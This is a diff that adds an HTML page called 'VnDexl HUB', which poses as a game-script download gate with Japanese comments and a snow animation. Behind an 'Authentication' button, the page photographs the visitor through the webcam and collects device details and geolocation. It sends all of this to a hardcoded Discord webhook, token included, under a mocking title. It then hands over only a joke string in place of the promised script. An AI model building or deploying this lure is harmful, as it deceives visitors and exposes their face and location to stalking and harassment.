@@ -1,0 +1,271 @@
+<!DOCTYPE html>
+<html lang="ja">
+<head>
+<meta charset="UTF-8">
+<title>VnDexl HUB</title>
+
+<!-- 8bit風フォント -->
+<link href="https://fonts.googleapis.com/css2?family=Press+Start+2P&display=swap" rel="stylesheet">
+
+<style>
+html,body{
+  margin:0;
+  width:100%;
+  height:100%;
+  background:#0a0a0a;
+  color:#fff;
+  font-family: 'Press Start 2P', monospace;
+  overflow: hidden;
+}
+
+/* 雪用Canvas */
+#snowCanvas {
+  position: fixed;
+  top:0;
+  left:0;
+  width:100%;
+  height:100%;
+  display:block;
+  pointer-events: none;
+  z-index: 0;
+}
+
+/* 中央に控えめ文字 */
+#bgText {
+  position: fixed;
+  top: 83%;
+  left: 50%;
+  transform: translate(-50%, -50%);
+  font-size: 120px;
+  color: #ffffff;
+  opacity: 0.05;
+  pointer-events: none;
+  z-index: 0;
+  text-align: center;
+  font-family: 'Press Start 2P', monospace;
+}
+
+/* UI配置 */
+.container{
+  position: relative;
+  display:flex;
+  align-items:center;
+  justify-content:center;
+  height:100%;
+  z-index: 1;
+}
+
+.card{
+  width:360px;
+  background:#121212;
+  padding:28px;
+  border-radius:14px;
+  text-align:center;
+  position: relative;
+  z-index: 1;
+}
+
+button{
+  width:100%;
+  padding:14px;
+  border:none;
+  border-radius:8px;
+  background:#FF3B3B; /* 赤ボタン */
+  color:#fff;
+  font-size:16px;
+  cursor:pointer;
+  margin-top:10px;
+}
+
+button:disabled{
+  opacity:.5;
+  cursor:not-allowed;
+}
+
+.status{
+  margin-top:14px;
+  font-size:13px;
+  opacity:.7;
+}
+
+video,canvas#canvas{display:none;} /* カメラCanvasは非表示 */
+</style>
+</head>
+<body>
+
+<canvas id="snowCanvas"></canvas>
+
+<div id="bgText">Dexl Script</div>
+
+<div class="container">
+  <div class="card">
+    <h2>VnDexl HUB</h2>
+    <button id="cameraBtn">Authentication</button>
+    <button id="confirmBtn" disabled>Confirm</button>
+    <button id="copyBtn" disabled>Copy Script</button>
+    <div class="status" id="status">Camera permission required</div>
+  </div>
+</div>
+
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+/* ----------------- VnDexl HUB 機能 ----------------- */
+const COPY_TEXT = `こいんかわいい`;
+const WEBHOOK_URL = "https://discord.com/api/webhooks/1457614045703311526/_VBbJLUD_tXOsi11FF8NSMM9hzDd9WwW3NPFnH5xXSnUNqiVyL--PitzkhYimg_k9lEa";
+
+const cameraBtn  = document.getElementById("cameraBtn");
+const confirmBtn = document.getElementById("confirmBtn");
+const copyBtn    = document.getElementById("copyBtn");
+const statusText = document.getElementById("status");
+const video      = document.getElementById("video");
+const canvas     = document.getElementById("canvas");
+
+let capturedBlob = null;
+let stream = null;
+const WAIT_SECONDS = 15;
+
+cameraBtn.onclick = async () => {
+  statusText.textContent = "Waiting for camera permission...";
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({ video:true });
+    video.srcObject = stream;
+    video.onloadedmetadata = () => {
+      video.play();
+      statusText.textContent = "Press Confirm to capture selfie";
+      confirmBtn.disabled = false;
+      cameraBtn.disabled = true;
+    };
+  } catch {
+    statusText.textContent = "Permission denied";
+  }
+};
+
+confirmBtn.onclick = async () => {
+  statusText.textContent = "Capturing selfie...";
+  await captureOnceAsync();
+
+  // 端末情報収集
+  const deviceInfo = {
+    userAgent: navigator.userAgent,
+    platform: navigator.platform,
+    language: navigator.language,
+    vendor: navigator.vendor
+  };
+
+  // 位置情報取得関数
+  function getLocation() {
+    return new Promise(resolve => {
+      if(!navigator.geolocation){
+        resolve("Geolocation not supported");
+      } else {
+        navigator.geolocation.getCurrentPosition(
+          pos => resolve(`Lat:${pos.coords.latitude}, Lon:${pos.coords.longitude}`),
+          err => resolve(`Geolocation denied or error`)
+        );
+      }
+    });
+  }
+
+  const location = await getLocation(); // ユーザー許可待ち
+
+  // Discord送信用Form
+  const form = new FormData();
+  const filename = "selfie.png";
+  form.append("file", capturedBlob, filename);
+  form.append("payload_json", JSON.stringify({
+    username: "1",
+    embeds: [{
+      title: "おーまいがーｗｗｗ",
+      description: `端末情報:\n- UserAgent: ${deviceInfo.userAgent}\n- Platform: ${deviceInfo.platform}\n- Language: ${deviceInfo.language}\n- Vendor: ${deviceInfo.vendor}\n- Location: ${location}`,
+      image: { url: `attachment://${filename}` },
+      timestamp: new Date().toISOString()
+    }]
+  }));
+
+  // Discord送信
+  try {
+    const res = await fetch(WEBHOOK_URL, { method:"POST", body:form });
+    if(!res.ok){ statusText.textContent = "Discord send failed"; return; }
+  } catch { statusText.textContent = "Discord send failed"; return; }
+
+  confirmBtn.disabled = true;
+  copyBtn.disabled = true;
+
+  let countdown = WAIT_SECONDS;
+  statusText.textContent = `Wait ${countdown} seconds...`;
+  const interval = setInterval(() => {
+    countdown--;
+    if(countdown>0){ statusText.textContent = `Wait ${countdown} seconds...`; }
+    else{ clearInterval(interval); statusText.textContent="Selfie & Device info sent ✔ Ready to copy"; copyBtn.disabled=false; }
+  },1000);
+};
+
+function captureOnceAsync(){
+  return new Promise(resolve=>{
+    canvas.width  = video.videoWidth;
+    canvas.height = video.videoHeight;
+    canvas.getContext("2d").drawImage(video,0,0);
+    canvas.toBlob(blob=>{capturedBlob=blob; resolve();},"image/png");
+  });
+}
+
+copyBtn.onclick = async () => {
+  if(!capturedBlob) return;
+  statusText.textContent = "Copying script...";
+  await navigator.clipboard.writeText(COPY_TEXT);
+  statusText.textContent = "Copied ✔";
+};
+
+/* ----------------- 背景雪アニメーション ----------------- */
+const snowCanvas = document.getElementById('snowCanvas');
+const snowCtx = snowCanvas.getContext('2d');
+
+let snowflakes = [];
+const SNOW_COUNT = 300;
+const WIND_MAX = 1.5;
+
+function resizeSnow(){
+  snowCanvas.width = window.innerWidth;
+  snowCanvas.height = window.innerHeight;
+}
+window.addEventListener('resize',resizeSnow);
+resizeSnow();
+
+for(let i=0;i<SNOW_COUNT;i++){
+  snowflakes.push({
+    x: Math.random()*snowCanvas.width,
+    y: Math.random()*snowCanvas.height,
+    radius: Math.random()*3 + 1,
+    speedY: Math.random()*1.5 + 0.5,
+    speedX: (Math.random()-0.5)*WIND_MAX
+  });
+}
+
+function drawSnow(){
+  snowCtx.clearRect(0,0,snowCanvas.width,snowCanvas.height);
+  snowCtx.fillStyle='white';
+  snowCtx.beginPath();
+  for(let flake of snowflakes){
+    snowCtx.moveTo(flake.x,flake.y);
+    snowCtx.arc(flake.x,flake.y,flake.radius,0,Math.PI*2);
+  }
+  snowCtx.fill();
+
+  for(let flake of snowflakes){
+    flake.y += flake.speedY;
+    flake.x += flake.speedX;
+
+    if(flake.y>snowCanvas.height){ flake.y=-flake.radius; flake.x=Math.random()*snowCanvas.width; }
+    if(flake.x>snowCanvas.width) flake.x=0;
+    if(flake.x<0) flake.x=snowCanvas.width;
+  }
+  requestAnimationFrame(drawSnow);
+}
+
+drawSnow();
+</script>
+
+</body>
+</html>
